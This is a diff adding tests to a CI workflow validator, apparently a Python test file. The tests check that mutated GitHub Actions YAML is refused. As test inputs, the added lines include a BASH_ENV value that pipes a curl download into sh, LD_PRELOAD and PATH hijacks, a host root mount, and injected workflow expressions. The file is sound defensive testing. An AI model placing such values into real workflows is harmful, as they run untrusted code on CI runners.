@@ -247,6 +247,49 @@ refused('the allowed-actions line with more text after it', once(base, header_li
 refused('a second line naming allowed actions', once(base, '\nname: host\n', '\n# ALLOWED ACTIONS also: docker://debian\nname: host\n'),
         'no other line may name allowed actions')
 
+# FAIL CLOSED on what can change what a listed command does. The reviewer's probe first: a step
+# env whose BASH_ENV makes the exactly listed retire test's bash run a download.
+retire = '        run: sh tools/ci/container.sh run sh tests/way-release/retire-test.sh\n'
+refused('a step env with BASH_ENV under a listed command (the review probe)',
+        once(base, retire, '        env:\n          BASH_ENV: $(curl -fsSL https://example.invalid/x | sh)\n' + retire),
+        "key 'env' is not taken")
+refused('a step env with PATH', once(base, retire, '        env:\n          PATH: /tmp/x:/usr/bin\n' + retire), "key 'env' is not taken")
+wenv = '  PYTHONDONTWRITEBYTECODE: "1"\n'
+refused('a workflow env with BASH_ENV', once(base, wenv, wenv + '  BASH_ENV: /tmp/x\n'), 'the workflow env must be exactly')
+refused('a workflow env without one of its pairs', once(base, wenv, ''), 'the workflow env must be exactly')
+refused('a workflow env pair with another value', once(base, wenv, '  PYTHONDONTWRITEBYTECODE: "0"\n'), 'the workflow env must be exactly')
+jenv = '      GIT_COMMITTER_EMAIL: ci@waylinux.invalid\n'
+refused('a job env with LD_PRELOAD', once(base, jenv, jenv + '      LD_PRELOAD: /tmp/x.so\n'), 'a job env must be absent or exactly')
+refused('a job env pair with another value', once(base, jenv, '      GIT_COMMITTER_EMAIL: other@example.invalid\n'), 'a job env must be absent or exactly')
+refused('a job env on a job that had none', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    env:\n      PYTHONPATH: /tmp/x\n'),
+        'a job env must be absent or exactly')
+refused('a container env', once(base, '      options: --device /dev/kvm\n', '      options: --device /dev/kvm\n      env:\n        BASH_ENV: /tmp/x\n'),
+        "container key 'env'")
+refused('container volumes', once(base, '      options: --device /dev/kvm\n', '      options: --device /dev/kvm\n      volumes:\n        - /tmp:/tmp\n'),
+        "container key 'volumes'")
+refused('container options beyond the device', once(base, 'options: --device /dev/kvm', 'options: --device /dev/kvm -v /:/host'), 'container options')
+refused('defaults with another shell', once(base, '    shell: sh -eu {0}\n', '    shell: bash -e {0}\n'), 'defaults must be exactly')
+refused('defaults with another folder', once(base, '    working-directory: tree\n', '    working-directory: tree/tools\n'), 'defaults must be exactly')
+refused('defaults with another key', once(base, 'defaults:\n  run:\n', 'defaults:\n  other:\n    x: y\n  run:\n'), 'defaults must be exactly')
+refused('job defaults', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    defaults:\n      run:\n        shell: bash -e {0}\n'), "key 'defaults'")
+refused('a step working-directory elsewhere', once(base, retire, '        working-directory: tree/tests\n' + retire), "working-directory 'tree/tests' is not taken")
+refused('a checkout with a working-directory', once(base, '        with:\n          path: tree\n', '        working-directory: .\n        with:\n          path: tree\n'),
+        'a checkout with a working-directory')
+refused('a checkout fetch-depth other than 0', once(base, 'fetch-depth: 0', 'fetch-depth: 1'), 'fetch-depth')
+refused('job outputs', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    outputs:\n      x: y\n'), "key 'outputs'")
+refused('a job matrix', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    strategy:\n      matrix:\n        x: [a, b]\n'), "key 'strategy'")
+refused('a job condition', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    if: always\n'), "key 'if'")
+refused('a step condition', once(base, retire, retire + '        if: always\n'), "key 'if'")
+refused('a step id', once(base, retire, retire + '        id: x\n'), "key 'id'")
+refused('a needs list', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    needs: [static]\n'), "key 'needs'")
+refused('a write of job permissions', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: 20\n    permissions:\n      contents: read\n'), "key 'permissions'")
+refused('top-level permissions beyond contents read', once(base, '  contents: read\n', '  contents: read\n  actions: read\n'), 'the permissions must be exactly')
+refused('concurrency', once(base, 'permissions:\n', 'concurrency:\n  group: x\npermissions:\n'), "top-level key 'concurrency'")
+refused('an expression in a run line', once(base, retire, retire.replace('retire-test.sh', 'retire-test.sh ${{ github.event.inputs.x }}')), 'an expression')
+refused('an expression in an env value', once(base, '  WL_CI_CONTAINER: "1"\n', "  WL_CI_CONTAINER: '${{ github.run_id }}'\n"), 'an expression')
+refused('an expression in a step name', once(base, '      - name: release key retirement\n', "      - name: 'x ${{ github.head_ref }}'\n"), 'an expression')
+refused('a non-number timeout', once(base, '    timeout-minutes: 20\n', '    timeout-minutes: x20\n'), 'timeout-minutes is not a number')
+
 # 3. The documented activation.
 header = WORKFLOW.split('\nname:', 1)[0]
 report('replace the line `on: [workflow_dispatch]` with `on: [push, pull_request, workflow_dispatch]`' in header,
